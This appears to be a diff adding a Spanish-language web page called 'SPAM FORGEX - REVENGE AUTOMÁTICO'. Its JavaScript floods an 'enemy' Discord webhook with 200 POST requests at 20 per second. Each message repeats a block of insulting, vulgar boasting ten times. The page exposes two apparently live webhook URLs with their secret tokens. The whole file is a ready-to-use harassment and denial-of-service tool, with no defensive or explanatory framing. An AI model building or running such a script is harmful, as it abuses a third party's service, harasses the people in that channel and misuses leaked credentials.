@@ -1,0 +1,103 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+<meta charset="UTF-8">
+<title>SPAM FORGEX - REVENGE AUTOMÁTICO</title>
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<style>
+  body {
+    margin:0;
+    background:#000;
+    color:#0f0;
+    font-family: 'Courier New', monospace;
+    padding:40px;
+    text-align:center;
+  }
+  h1 {
+    color:#ff00ff;
+    text-shadow:0 0 10px #ff00ff;
+    font-size:3.5rem;
+  }
+  button {
+    background:#ff00ff;
+    color:#000;
+    padding:25px 80px;
+    font-size:2rem;
+    border:none;
+    border-radius:25px;
+    cursor:pointer;
+    box-shadow:0 0 40px #ff00ff;
+    margin:40px;
+  }
+  button:hover {
+    background:#00ffff;
+    box-shadow:0 0 60px #00ffff;
+  }
+  #status {
+    font-size:1.8rem;
+    margin:50px;
+    color:#00ff00;
+    max-height:300px;
+    overflow-y:auto;
+  }
+</style>
+</head>
+<body>
+
+<h1>SPAM FORGEX - REVENGE AUTOMÁTICO</h1>
+<p>Webhook enemiga: https://discord.com/api/webhooks/1460043601789845625/8LkgnCiB-nO62qRDBPs5b0UMW8FoljC8GcfYPovbOMlkEGTDe1P1nZG76du8anLDYKFQ</p>
+
+<button onclick="iniciarSpamAuto()">INICIAR SPAM AUTOMÁTICO (20 por segundo)</button>
+
+<div id="status">Esperando... 🔥</div>
+
+<script>
+const WEBHOOK_ENEMIGA = "https://discord.com/api/webhooks/1461147525091295395/b2A6KhrcakPLuAeXeBuZvFCCjAzIALBtsrmX2DgjzzH_8UlfgigJ1S4MrDanYwiWUnRH";
+
+const MENSAJE_LARGO = `
+FORGEX COMUNIDAD FELIZ NOCHE A TODOS 🌙✨🔥  
+Somos los más cabrones de El Salvador y del pinche mundo entero 😈  
+Que los haters se jodan, que los envidiosos se mueran de rabia 😂  
+FORGEX NO MUERE, FORGEX CRECE, FORGEX DOMINA TODO 🔥💀  
+Aquí mandamos nosotros, los demás que se vayan a mamar verga al monte 🌵  
+Buenas noches a los real, y que los fake se queden sin luz, sin internet y sin vida ⚡🚫  
+FORGEX 2026 - EL AÑO DE LA DOMINACIÓN TOTAL 🌍  
+Duerman bien cabrones... o mejor no duerman, sigan rompiendo madres hasta el amanecer 😏  
+FORGEX COMUNIDAD - LOS QUE MANDAN, LOS QUE NO SE RAJAN, LOS QUE SIEMPRE GANAN 💪😈  
+FORGEX ES LA LEY, LOS DEMÁS SON PAYASOS 🤡  
+Que se jodan los que nos tiran mierda, nosotros seguimos en la cima 🏆  
+FELIZ NOCHE A LOS QUE SABEN, Y A LOS QUE NO... QUE SE VAYAN A LLORAR A OTRO LADO 😭  
+FORGEX FOREVER - LOS REYES DEL CAOS Y LA DOMINACIÓN 🔥🔥🔥
+`.repeat(10); // Repetido 10 veces para que cada mensaje sea bien largo y pesado (más de 800 caracteres)
+
+async function enviarMensaje() {
+    try {
+        await fetch(WEBHOOK_ENEMIGA, {
+            method: 'POST',
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify({ content: MENSAJE_LARGO })
+        });
+        document.getElementById('status').innerHTML += "<br>Mensaje enviado... 🔥";
+        document.getElementById('status').scrollTop = document.getElementById('status').scrollHeight;
+    } catch(e) {
+        document.getElementById('status').innerHTML += "<br>Error: " + e;
+    }
+}
+
+function iniciarSpamAuto() {
+    document.getElementById('status').innerHTML = "SPAM AUTOMÁTICO INICIADO... 🔥🔥🔥<br>";
+    let contador = 0;
+    const maxMensajes = 200; // 10 segundos a 20 por segundo = 200 mensajes
+    const intervalo = setInterval(async () => {
+        await enviarMensaje();
+        contador++;
+        if (contador >= maxMensajes) {
+            clearInterval(intervalo);
+            document.getElementById('status').innerHTML += "<br><br>SPAM FINALIZADO (200 mensajes enviados) 😈🔥";
+        }
+    }, 50); // 50ms = 20 mensajes por segundo
+}
+</script>
+
+</body>
+</html>
